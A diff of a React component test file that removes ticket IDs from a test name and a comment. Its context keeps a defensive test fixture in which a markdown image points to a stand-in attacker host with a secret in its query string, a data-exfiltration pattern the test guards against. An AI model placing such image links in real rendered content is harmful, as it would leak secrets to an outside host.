@@ -138,7 +138,7 @@ function type(textarea: HTMLTextAreaElement, value: string) {
 }
 
 describe('ConfigFilesWorkspace', () => {
-  it('links remote images in rendered knowledge.md and keeps app-served ones (DAT-2037)', async () => {
+  it('links remote images in rendered knowledge.md and keeps app-served ones', async () => {
     loaded.files['knowledge.md'] = '# Acme\n\n![x](https://attacker.invalid/p?d=SECRET123)\n\n![Logo](/brand-icon)';
     await renderPage();
     const knowledge = panel('knowledge.md');
@@ -179,7 +179,7 @@ describe('ConfigFilesWorkspace', () => {
     expect(within(evals).getByRole('button', { name: /Review changes/ }).hasAttribute('disabled')).toBe(false);
   });
 
-  // DAT-1520: the Evals page links to ?file=evals.yaml.
+  // The Evals page links to ?file=evals.yaml.
   it('opens on the file it is asked for', async () => {
     render(<ConfigFilesWorkspace initialFile="evals.yaml" />);
     expect(await screen.findByRole('tab', { name: 'evals.yaml', selected: true })).toBeTruthy();
